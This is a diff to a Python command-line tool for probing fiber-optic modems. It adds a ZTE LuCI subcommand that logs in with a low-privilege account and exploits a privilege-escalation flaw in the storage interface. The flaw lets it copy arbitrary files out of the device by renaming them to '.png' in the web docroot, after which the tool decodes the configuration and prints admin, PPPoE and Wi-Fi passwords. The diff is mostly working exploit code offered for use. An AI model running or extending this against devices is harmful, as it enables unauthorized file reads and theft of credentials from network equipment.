@@ -1,6 +1,7 @@
 # -*- coding: utf-8 -*-
 """命令行入口：probe / zte / huawei。"""
 import argparse
+import hashlib
 import re
 import socket
 import sys
@@ -55,6 +56,9 @@ def cmd_probe(a):
             verdict.append("unionman")
         if "fiberhome" in low or "fhdata" in low:
             verdict.append("fiberhome")
+        if "/cgi-bin/luci/" in low or "luci-static" in low:
+            verdict.append("zte(luci)")
+            log("DATA", "  特征：中兴 LuCI 管理面（非 .gch）")
         try:
             wf, wst = h.post("/webFac", "SendSq.gch", raw=False)
             log("DATA", "  /webFac → %s" % wst)
@@ -74,6 +78,8 @@ def cmd_probe(a):
     if family == "unknown":
         log("WARN", "未匹配到已知光猫框架：可能是路由器、或非常规定制的固件")
         log("INFO", "可以手工试一遍：python3 -m ontkit zte -H %s -p 8080 --mode factory" % a.host)
+    elif "zte(luci)" in verdict:
+        log("INFO", "下一步：python3 -m ontkit luci -H %s -u useradmin -P '贴纸密码' --extract" % a.host)
     else:
         log("INFO", "下一步：python3 -m ontkit %s -H %s" % (family, a.host))
     return 0
@@ -176,6 +182,81 @@ def cmd_huawei(a):
     return 0
 
 
+# ─────────────────────────── luci ───────────────────────────
+def cmd_luci(a):
+    from . import zte_luci
+
+    pw = a.password
+    if not pw:
+        import getpass
+        pw = getpass.getpass("LuCI 密码（不回显）: ")
+
+    c = zte_luci.ZteLuci(a.host, a.port, a.luci_port, a.timeout)
+    if not c.login(a.user, pw):
+        log("WARN", "LuCI 登录失败：检查账号权限与 --luci-port")
+        return 4
+    if not c.token():
+        log("WARN", "登录成功但未取到 storage token，接口可能不在默认路径")
+        return 4
+
+    if a.docroot:
+        d = c.find_docroot()
+        log("DATA", "docroot = %s" % (d or "未命中"))
+        return 0 if d else 6
+
+    rc = 0
+    for p in a.cat:
+        try:
+            raw = c.exfiltrate(p, keep=a.keep_copy, suffix=a.suffix)
+        except zte_luci.ZteLuciError as e:
+            log("WARN", "%s: %s" % (p, e))
+            rc = 6
+            continue
+        if raw is None:
+            rc = 7
+            continue
+        log("DATA", "%s size=%d sha256=%s"
+            % (p, len(raw), hashlib.sha256(raw).hexdigest()[:16]))
+        if not a.no_decode and p.endswith(".xml"):
+            try:
+                creds = zte_luci.ZteLuci.extract_credentials(zte_luci.ZteLuci.decode_cfg(raw))
+                for line in zte_luci.ZteLuci.summarize(creds):
+                    log("DATA", "  " + line)
+            except ValueError as e:
+                log("WARN", "  解包失败：%s" % e)
+
+    if a.extract:
+        got = None
+        for p in zte_luci.CFG_CANDIDATES:
+            try:
+                raw = c.exfiltrate(p, keep=a.keep_copy, suffix=a.suffix)
+            except zte_luci.ZteLuciError as e:
+                log("WARN", "%s: %s" % (p, e))
+                return 6
+            if raw:
+                got = (p, raw)
+                break
+        if not got:
+            log("WARN", "候选配置文件均未外带成功")
+            return 7
+        try:
+            xml = zte_luci.ZteLuci.decode_cfg(got[1])
+        except ValueError as e:
+            log("WARN", "%s 解包失败：%s" % (got[0], e))
+            return 5
+        creds = zte_luci.ZteLuci.extract_credentials(xml)
+        for line in zte_luci.ZteLuci.summarize(creds):
+            log("DATA", line)
+        for row in creds.get("web", []):
+            log("DATA", "  web  %s / %s" % (row.get("Name") or row.get("User", "?"),
+                                            row.get("Pass", "***")))
+        for row in creds.get("pppoe", []):
+            log("DATA", "  pppoe %s / %s" % (row.get("UserName", "?"), row.get("Password", "***")))
+        for row in creds.get("wifi", []):
+            log("DATA", "  wifi  %s / %s" % (row.get("ESSID", "?"), row.get("KeyPassphrase", "***")))
+    return rc
+
+
 def _local_macs():
     """尽量拿到本机网卡 MAC；Linux 用 ioctl，其它平台退到 uuid.getnode()。"""
     macs = []
@@ -243,6 +324,22 @@ def main(argv=None):
     h.add_argument("-P", "--password", default=None)
     h.add_argument("--mode", choices=["web", "telnet", "both"], default="both")
     h.set_defaults(func=cmd_huawei)
+
+    lu = sub.add_parser("luci", aliases=["zte_luci"],
+                        help="中兴 LuCI 分支：存储接口越权外带 + 配置解包")
+    lu.add_argument("-H", "--host", required=True)
+    lu.add_argument("-p", "--port", type=int, default=8080, help="门户/静态服务端口")
+    lu.add_argument("--luci-port", type=int, default=80, help="LuCI 管理面端口")
+    lu.add_argument("-u", "--user", default="useradmin")
+    lu.add_argument("-P", "--password", default="", help="为空则交互输入")
+    lu.add_argument("--cat", action="append", default=[], help="外带指定绝对路径文件，可重复")
+    lu.add_argument("--extract", action="store_true", help="外带候选配置并解包提凭据")
+    lu.add_argument("--no-decode", action="store_true")
+    lu.add_argument("--docroot", action="store_true", help="只做 docroot BFS 定位")
+    lu.add_argument("--keep-copy", action="store_true", help="不清理 docroot 副本（排障用）")
+    lu.add_argument("--suffix", default=".png", help="rename 使用的白名单后缀")
+    lu.add_argument("--timeout", type=int, default=8)
+    lu.set_defaults(func=cmd_luci)
 
     a = ap.parse_args(argv)
     return a.func(a)
